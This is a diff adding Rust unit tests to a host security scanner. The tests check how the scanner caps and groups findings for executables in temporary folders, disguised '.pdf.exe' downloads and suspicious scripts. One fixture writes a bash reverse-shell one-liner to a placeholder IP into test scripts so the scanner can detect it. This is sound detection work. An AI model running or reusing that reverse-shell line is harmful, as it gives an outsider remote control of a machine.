@@ -6,6 +6,7 @@ use scanner::baseline::Baseline;
 use scanner::config::Config;
 use scanner::{run_scan, ModuleId, ScanOptions, Severity, SysRoot};
 use std::fs;
+use std::os::unix::fs::PermissionsExt;
 use std::path::{Path, PathBuf};
 
 fn write(root: &Path, abs: &str, content: &str) {
@@ -282,4 +283,79 @@ fn what_cannot_be_decoded_is_left_as_it_is_and_the_raw_text_stays_in_the_report(
     let report = scan(root, &[ModuleId::Persistence], None);
     let found = report.findings.iter().find(|f| f.rule == "PERS-SYSTEMD-EXEC").expect("finding");
     assert!(found.evidence.contains("/t\\x6dp/evil"), "{}", found.evidence);
+}
+
+// ------------------------------------------------------------------ TASK-05
+
+fn script(root: &Path, abs: &str, content: &str) {
+    write(root, abs, content);
+    fs::set_permissions(root.join(abs.trim_start_matches('/')), fs::Permissions::from_mode(0o755)).expect("chmod");
+}
+
+fn tmp_findings(root: &Path) -> Vec<scanner::finding::Finding> {
+    scan(root, &[ModuleId::FsPerms], None).findings.into_iter().filter(|f| f.rule == "FS-TMP-EXEC").collect()
+}
+
+#[test]
+fn many_harmless_folders_do_not_hide_a_hidden_program() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    for n in 0..41 {
+        script(root, &format!("/tmp/d{n:02}/run.sh"), "#!/bin/sh\necho hi\n");
+    }
+    script(root, "/var/tmp/.x/a", "\u{7f}ELF hidden program");
+    let found = tmp_findings(root);
+    let hidden = found.iter().find(|f| f.title.contains("/var/tmp/.x")).expect("a finding of its own");
+    assert_eq!(hidden.severity, Severity::High);
+    assert!(found.len() <= 42, "{}", found.len());
+}
+
+#[test]
+fn more_than_forty_serious_folders_leave_one_finding_for_the_rest() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    for n in 0..45 {
+        script(root, &format!("/dev/shm/d{n:02}/a"), "\u{7f}ELF program");
+    }
+    let found = tmp_findings(root);
+    assert_eq!(found.iter().filter(|f| f.title.starts_with("Program file(s) in a temporary folder")).count(), 40);
+    let rest = found.iter().find(|f| f.title.starts_with("More temporary folders")).expect("one for the rest");
+    assert_eq!(rest.severity, Severity::High);
+    assert_eq!(rest.subjects.len(), 5, "every omitted file is a subject: {:?}", rest.subjects);
+    assert!(rest.subjects.iter().all(|s| s.starts_with("/dev/shm/d")));
+}
+
+#[test]
+fn disguised_files_and_suspicious_scripts_are_counted_apart_in_a_download_folder() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+    for n in 0..25 {
+        script(root, &format!("/home/anna/Downloads/doc{n:02}.pdf.exe"), "MZ not a document");
+        script(
+            root,
+            &format!("/home/anna/Downloads/tool{n:02}.sh"),
+            "#!/bin/bash\nbash -i >& /dev/tcp/1.2.3.4/4 0>&1\n",
+        );
+    }
+    let report = scan(root, &[ModuleId::FsPerms], None);
+    let of = |rule: &str| report.findings.iter().filter(|f| f.rule == rule).collect::<Vec<_>>();
+    // 20 of each shown on their own, and one finding for the five left of each
+    let (disguised, scripts) = (of("FS-DOWNLOAD-DISGUISED"), of("FS-SCRIPT-SUSPICIOUS"));
+    assert_eq!(
+        disguised.iter().filter(|f| f.title.starts_with("File that pretends")).count(),
+        20,
+        "{}",
+        disguised.len()
+    );
+    assert_eq!(
+        scripts.iter().filter(|f| f.title.starts_with("Script with suspicious")).count(),
+        20,
+        "{}",
+        scripts.len()
+    );
+    let more_scripts = scripts.iter().find(|f| f.title.starts_with("More ")).expect("one for the rest");
+    assert_eq!(more_scripts.severity, Severity::High);
+    assert_eq!(more_scripts.subjects.len(), 5);
+    assert!(disguised.iter().any(|f| f.title.starts_with("More ") && f.subjects.len() == 5));
 }
